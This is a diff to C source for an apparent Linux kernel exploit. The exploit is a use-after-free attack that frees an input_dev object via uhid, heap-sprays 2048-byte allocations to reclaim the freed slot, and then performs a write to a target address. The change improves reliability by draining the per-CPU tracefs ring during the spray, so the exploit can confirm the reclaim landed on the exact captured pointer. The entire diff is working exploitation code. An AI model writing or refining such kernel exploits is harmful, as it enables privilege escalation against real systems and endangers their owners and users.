@@ -1195,6 +1195,14 @@ static int trace_touch_candidates(const unsigned char *b, size_t n,
     return nseen;
 }
 
+static long g_spray_pid_n, g_spray_ptr_n, g_spray_req_n, g_spray_site_n;
+static unsigned long long g_spray_bytes;
+static unsigned long long g_spray_site_sample;
+static unsigned long g_spray_site_low_sample;
+static unsigned long long g_spray_ptr_req_sample;
+static unsigned long long g_spray_ptr_site_sample;
+static unsigned long g_spray_ptr_low_sample;
+
 static int trace_spray_verified(const unsigned char *b, size_t n,
                                 int pid, unsigned long long want_ptr) {
     for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
@@ -1232,14 +1240,88 @@ static int trace_spray_verified(const unsigned char *b, size_t n,
                 unsigned long long req = trace_u64(b, p + 24);
                 unsigned long low = site & 0x1fffff;
 
-                if (ptr == want_ptr && req == TRACE_SPRAY_REQ &&
-                    low == TRACE_SPRAY_SITE_LOW21)
-                    return 1;
+                g_spray_pid_n++;
+                if (ptr == want_ptr) {
+                    g_spray_ptr_n++;
+                    g_spray_ptr_req_sample = req;
+                    g_spray_ptr_site_sample = site;
+                    g_spray_ptr_low_sample = low;
+                    if (req == TRACE_SPRAY_REQ) {
+                        g_spray_req_n++;
+                        g_spray_site_sample = site;
+                        g_spray_site_low_sample = low;
+                        if (low == TRACE_SPRAY_SITE_LOW21) {
+                            g_spray_site_n++;
+                            return 1;
+                        }
+                    }
+                }
             }
             if (total < 4)
                 break;
             o += total;
         }
+    }
+    return 0;
+}
+
+static int trace_spray_scan_fd(int fd, unsigned char *tb, size_t cap,
+                               int pid, unsigned long long want_ptr) {
+    size_t tot = 0;
+
+    while (tot < cap) {
+        ssize_t n = read(fd, tb + tot, cap - tot);
+
+        if (n < 0 && errno == EINTR)
+            continue;
+        if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK))
+            break;
+        if (n <= 0)
+            break;
+        tot += (size_t)n;
+    }
+    if (tot > 0) {
+        g_spray_bytes += (unsigned long long)tot;
+        return trace_spray_verified(tb, tot, pid, want_ptr);
+    }
+    return 0;
+}
+
+/* AVC-only variant of spray_spread(): poll and consume the capture CPU's
+ * already-open trace_pipe_raw after every chunk so the per-CPU ring cannot
+ * wrap and overwrite the reclaim record before it is verified.  Keeping the
+ * fd open avoids allocating trace iterator objects while the freed input_dev
+ * slot is waiting to be reclaimed.  Timing uses the same absolute chunk
+ * schedule as spray_spread(). */
+static int avc_spray_spread_verified(int fd, int pid,
+                                     unsigned long long want_ptr,
+                                     long n, long ms,
+                                     const unsigned char *buf,
+                                     unsigned char *tb, size_t cap,
+                                     int *matched) {
+    const long chunk = 384;
+    long chunks = (n + chunk - 1) / chunk;
+    long long start_us, total_us;
+
+    if (n <= 0)
+        return 0;
+    if (ms < 1)
+        ms = 1;
+    start_us = now_us_mono();
+    total_us = (long long)ms * 1000LL;
+    for (long c = 0; c < chunks; c++) {
+        long k = (c == chunks - 1) ? n - chunk * (chunks - 1) : chunk;
+
+        if (c > 0) {
+            long long due = start_us + total_us * c / (chunks - 1);
+
+            sleep_until_us(due);
+        }
+        if (k > 0 && spray_fire(k, buf) < 0)
+            return -1;
+        if (!*matched &&
+            trace_spray_scan_fd(fd, tb, cap, pid, want_ptr))
+            *matched = 1;
     }
     return 0;
 }
@@ -1602,7 +1684,7 @@ static int avc_direct_uaf_write_verified_ex(unsigned long long target,
     int fd_t = -1, fd_p = -1;
     int rc = -1;
     cpu_set_t saved_aff;
-    int pinned = 0, trace_active = 0;
+    int pinned = 0, trace_active = 0, trace_fd = -1;
     unsigned long long touch_ptr = 0;
     unsigned long long touch_cands[3];
     int touch_cpu = -1, touch_count = 0, touch_ambig = 0;
@@ -1701,6 +1783,31 @@ static int avc_direct_uaf_write_verified_ex(unsigned long long target,
         perror("sched_getaffinity");
         goto out;
     }
+    /* Second trace window: start it before the free so no tracefs setup
+     * window sits between uhid_destroy() and the spray.  Each spray chunk
+     * is drained while tracing is live: the 1410 KB per-CPU ring would
+     * otherwise wrap during a 16384-write run and overwrite the reclaim
+     * record. */
+    trace_reset();
+    sleep_ms_exact(1);
+    {
+        char path[128];
+
+        snprintf(path, sizeof(path),
+                 TR_PATH "/per_cpu/cpu%d/trace_pipe_raw", touch_cpu);
+        trace_fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+        if (trace_fd < 0) {
+            fprintf(stderr, "[-] direct_uaf: spray trace open failed "
+                    "errno=%d\n", errno);
+            goto out;
+        }
+    }
+    if (trace_wr(TR_PATH "/tracing_on", "1") != 0) {
+        fprintf(stderr, "[-] direct_uaf: spray trace on failed\n");
+        goto out;
+    }
+    trace_active = 1;
+    sleep_ms_exact(1);
     /* Drain previous skbs and free the target on the verified allocation
      * CPU, then restore the caller's mask before spraying. */
     pinned = 1;
@@ -1716,46 +1823,41 @@ static int avc_direct_uaf_write_verified_ex(unsigned long long target,
         goto out;
     }
     pinned = 0;
-    /* Second trace window: require proof that a 2048-byte spray allocation
-     * landed on the exact captured pointer on the capture CPU in this
-     * process before the pad MUTE report is allowed to fire. */
-    trace_reset();
-    sleep_ms_exact(1);
-    if (trace_wr(TR_PATH "/tracing_on", "1") != 0) {
-        fprintf(stderr, "[-] direct_uaf: spray trace on failed\n");
-        goto out;
-    }
-    trace_active = 1;
-    sleep_ms_exact(1);
-    if (spray_spread(spray_n, spread_ms, spray_buf) < 0)
-        goto out;
-    sleep_ms_exact(1);
-    if (trace_wr(TR_PATH "/tracing_on", "0") != 0) {
-        fprintf(stderr, "[-] direct_uaf: spray trace off failed\n");
-        goto out;
-    }
-    trace_active = 0;
-    sleep_ms_exact(1);
     {
-        int ncpu = trace_nr_cpus();
         int matched = 0;
-        long last_tn = 0;
 
-        for (int c = 0; c < ncpu; c++) {
-            long tn = trace_read_cpu(c, tb, TRACE_BUF_BYTES);
-
-            if (c == touch_cpu) {
-                last_tn = tn;
-                if (tn > 0 &&
-                    trace_spray_verified(tb, (size_t)tn, (int)getpid(),
-                                         touch_ptr))
-                    matched = 1;
-            }
+        g_spray_pid_n = g_spray_ptr_n = g_spray_req_n = g_spray_site_n = 0;
+        g_spray_bytes = 0;
+        g_spray_site_sample = 0;
+        g_spray_site_low_sample = 0;
+        g_spray_ptr_req_sample = 0;
+        g_spray_ptr_site_sample = 0;
+        g_spray_ptr_low_sample = 0;
+        if (avc_spray_spread_verified(trace_fd, (int)getpid(), touch_ptr,
+                                      spray_n, spread_ms, spray_buf,
+                                      tb, TRACE_BUF_BYTES, &matched) < 0)
+            goto out;
+        sleep_ms_exact(1);
+        if (trace_wr(TR_PATH "/tracing_on", "0") != 0) {
+            fprintf(stderr, "[-] direct_uaf: spray trace off failed\n");
+            goto out;
         }
+        trace_active = 0;
+        sleep_ms_exact(1);
+        if (!matched &&
+            trace_spray_scan_fd(trace_fd, tb, TRACE_BUF_BYTES,
+                                (int)getpid(), touch_ptr))
+            matched = 1;
         if (!matched) {
             fprintf(stderr,
                     "[-] direct_uaf: reclaim unverified ptr=%#llx cpu=%d "
-                    "n=%ld\n", touch_ptr, touch_cpu, last_tn);
+                    "bytes=%llu pidn=%ld ptrn=%ld preq=%llu psite=%#llx "
+                    "plow=%#lx reqn=%ld siten=%ld site=%#llx low=%#lx\n",
+                    touch_ptr, touch_cpu, g_spray_bytes,
+                    g_spray_pid_n, g_spray_ptr_n, g_spray_ptr_req_sample,
+                    g_spray_ptr_site_sample, g_spray_ptr_low_sample,
+                    g_spray_req_n, g_spray_site_n, g_spray_site_sample,
+                    g_spray_site_low_sample);
             goto out;
         }
     }
@@ -1775,6 +1877,8 @@ static int avc_direct_uaf_write_verified_ex(unsigned long long target,
 out:
     if (trace_active)
         (void)trace_wr(TR_PATH "/tracing_on", "0");
+    if (trace_fd >= 0)
+        close(trace_fd);
     if (pinned)
         (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
     if (fd_p >= 0) {
